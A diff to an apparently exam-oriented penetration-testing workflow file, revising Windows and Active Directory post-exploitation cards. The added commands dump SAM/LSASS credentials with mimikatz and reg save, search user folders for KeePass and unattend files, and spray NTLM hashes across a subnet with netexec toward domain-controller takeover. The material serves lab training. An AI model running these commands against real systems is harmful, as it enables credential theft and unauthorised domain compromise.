@@ -17909,11 +17909,11 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Flag captured, credentials dumped, and you know whether this host pivots or is domain-joined. Record it in Evidence."
+    "when": "Flag captured, every store dumped, hashes sprayed and you know whether this host pivots or is domain-joined. Record it in Evidence, then the next box."
    },
    {
     "set": "done_none",
-    "when": "All four stores dumped and nothing reusable came out, and the host is neither dual-homed nor domain-joined - COMPLETE."
+    "when": "All stores dumped and nothing reusable came out, and the host is neither dual-homed nor domain-joined - COMPLETE. Next box."
    },
    {
     "set": "working",
@@ -17934,20 +17934,20 @@
     "explanation": "Parse the saved hives on Kali. -security is what turns the DCC2 cache and the _SC_ service passwords into readable output"
    },
    {
-    "cmd": "dir C:\\windows.old\\Windows\\System32\\config\\",
-    "explanation": "The fourth store. Old hives here held the account that reached the DC in two of the three challenge labs while the live SAM showed nothing"
+    "cmd": "dir C:\\windows.old\\Windows\\System32\\config\\ & cmdkey /list",
+    "explanation": "The fourth store and the fifth: old hives from a previous install, and saved Credential Manager entries usable with runas /savecred"
    },
    {
-    "cmd": "mimikatz.exe \"privilege::debug\" \"lsadump::sam\" \"lsadump::secrets\" \"lsadump::cache\" \"exit\"",
-    "explanation": "The same three stores from inside mimikatz when you would rather not write files to disk"
+    "cmd": "dir /s /b C:\\Users\\*.txt C:\\Users\\*.xml C:\\Users\\*.kdbx C:\\Users\\*.config 2>nul | findstr /v AppData",
+    "explanation": "Loot on disk: every user's notes, configs, KeePass databases and unattend files. Passwords written down beat passwords cracked"
    },
    {
     "cmd": "systeminfo | findstr /i \"domain\" & nltest /dsgetdc:<DOMAIN>",
-    "explanation": "Step four: domain-joined or not. It decides whether the loot gets filed or sprayed across the domain"
+    "explanation": "Domain-joined or not. WORKGROUP: file the loot and move to the next box. A real domain: everything above is now domain loot - switch to the AD Set post-exploitation card and spray it"
    },
    {
-    "cmd": "cmdkey /list",
-    "explanation": "Stored credentials usable with runas /savecred without ever knowing the password"
+    "cmd": "nxc smb $SUBNET -u '<USER>' -H '<NTHASH>' --local-auth --continue-on-success",
+    "explanation": "Move on: every hash across every other box as a local account before you start the next one from scratch. Then clean up what you changed on this host"
    }
   ],
   "install": "mimikatz is not on the target for you - transfer mimikatz.exe yourself. Kali ships a copy under /usr/share/windows-resources/mimikatz when that package is installed.",
@@ -17977,7 +17977,8 @@
     "title": "Mimikatz reference commands",
     "why": "every mimikatz module in one place, with the syntax"
    }
-  ]
+  ],
+  "workflow": true
  },
  {
   "id": "v3-wpe-9",
@@ -21213,8 +21214,8 @@
  {
   "id": "v3-sa-postwin",
   "phase": "AD Set: Windows Post-Exploitation",
-  "title": "Windows post-exploit — shell, flag, dump, pivot",
-  "description": "On the AD set you arrive with a credential, not a shell. The order is fixed by what a revert destroys and what each step needs: shell, then flag, then every credential store, then the network position. A domain user is authenticated as DOMAIN/user; the ./ form is for LOCAL accounts only and is the fallback, not the default, here.",
+  "title": "Windows post-exploit — shell, flag, dump, spray, move on",
+  "description": "On the AD set you arrive with a credential, not a shell. Shell, flag, dump every store, then every hash goes across the set and at the DC before you touch the next box. A domain user is DOMAIN/user; the ./ form is for LOCAL accounts only.",
   "commands": [
    {
     "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
@@ -21289,11 +21290,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Shell taken, flag captured and screenshotted, hashes or a plaintext recovered. Record it in Evidence, then: spray every one of them across the set - a local admin hash on one member server is frequently the local admin on the next."
+    "when": "Shell, flag, dump and spray all done and something new works somewhere. Record it in Evidence and file every hit in Loot with the box it works on. If it works on the DC - go there now. Otherwise work the box it opened.",
+    "next": "v3-ad-newcred-loop"
    },
    {
     "set": "done_none",
-    "when": "Shell and flag done; the dump ran and nothing reusable came out, and no second interface - this host’s value was its flag and its position. COMPLETE."
+    "when": "Shell and flag done; every hash sprayed and nothing new reached anywhere, no second interface. This host's value was its flag. Next box, or the BloodHound path from what you own.",
+    "next": "v3-ad-1"
    },
    {
     "set": "review",
@@ -21307,33 +21310,34 @@
   "alternatives": [
    {
     "cmd": "impacket-wmiexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
-    "explanation": "WHEN psexec is caught or the ADMIN$ write fails: same SYSTEM-level execution over WMI, no service binary dropped"
-   },
-   {
-    "cmd": "impacket-secretsdump ./'<USER>':'<PASS>'@$IP",
-    "explanation": "WHEN the credential is a LOCAL account, not a domain one: ./ selects local authentication"
+    "explanation": "Shell fallback - only if psexec is caught or the ADMIN$ write fails: the same SYSTEM-level execution over WMI with no service binary dropped. A LOCAL account (a SAM hash from another box) is ./'<USER>' in place of DOMAIN/ on every impacket command here. Then back to the flag"
    },
    {
     "cmd": "mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"sekurlsa::tickets\" \"exit\"",
-    "explanation": "WHEN you want what the remote dump cannot see: in-memory plaintext, wdigest and Kerberos tickets for every logged-on session. Reads LSASS, so this is the one AV blocks",
+    "explanation": "Dump what the remote secretsdump cannot see: in-memory plaintext, wdigest and Kerberos tickets for every logged-on session. Upload mimikatz.exe from the SYSTEM shell; if AV eats it, go to the next step instead",
     "env": "windows"
    },
    {
-    "cmd": "reg save HKLM\\SAM sam.bak & reg save HKLM\\SYSTEM sys.bak & reg save HKLM\\SECURITY sec.bak",
-    "explanation": "WHEN the remote dump is refused: save the hives from the SYSTEM shell and run secretsdump -sam -system -security LOCAL on Kali",
+    "cmd": "reg save HKLM\\SAM sam.bak & reg save HKLM\\SYSTEM sys.bak & reg save HKLM\\SECURITY sec.bak & dir C:\\windows.old\\Windows\\System32\\config\\",
+    "explanation": "Dump the hives when the remote dump was refused, and look for the fourth store: windows.old held the account that reached the DC in two of the three challenge labs. Parse on Kali with secretsdump -sam -system -security LOCAL",
     "env": "windows"
    },
    {
-    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
-    "explanation": "WHEN the credential is NOT local admin: a shell in the user’s own context for browsing and PowerShell, with upload and download built in"
+    "cmd": "cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.xml C:\\Users\\*.kdbx C:\\Users\\*.config 2>nul | findstr /v AppData",
+    "explanation": "Grab the loot on disk: saved Credential Manager entries, then every user's notes, config, KeePass and unattend files. This is where the service-account password is written down",
+    "env": "windows"
    },
    {
-    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /d:'<DOMAIN>' /cert:ignore /dynamic-resolution +clipboard",
-    "explanation": "WHEN you need to see the desktop rather than script it. Needs Remote Desktop Users or admin"
+    "cmd": "nxc smb $SUBNET -u '<USER>' -H '<NTHASH>' --local-auth --continue-on-success",
+    "explanation": "Rise and move: every local hash goes across the whole set as a LOCAL account. A local Administrator hash on one member server is frequently the local Administrator on the next. File each hit in Loot with the box it works on"
    },
    {
-    "cmd": "cmdkey /list & systeminfo | findstr /i \"domain\" & nltest /dsgetdc:<DOMAIN>",
-    "explanation": "Stored Credential Manager entries, and confirmation of which domain and DC this host answers to"
+    "cmd": "nxc smb $SUBNET -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "Then every domain credential and DCC2-cracked password across the set as a DOMAIN account, the DC included. Pwn3d! on the DC is the domain takeover - the tell above turns green when you file it"
+   },
+   {
+    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
+    "explanation": "Nothing new reached the DC? Re-collect with the new principal, Mark as Owned, and run Shortest Path from Owned Principals. Then: a second subnet means a tunnel; otherwise the next box's assume-breach workflow"
    }
   ],
   "install": "mimikatz is not on the target - transfer mimikatz.exe yourself from /usr/share/windows-resources/mimikatz. The primary route needs nothing on the target at all.",
@@ -21348,7 +21352,8 @@
     "title": "Mimikatz reference commands",
     "why": "every mimikatz module in one place, with the syntax"
    }
-  ]
+  ],
+  "workflow": true
  },
  {
   "id": "v3-ad-7",
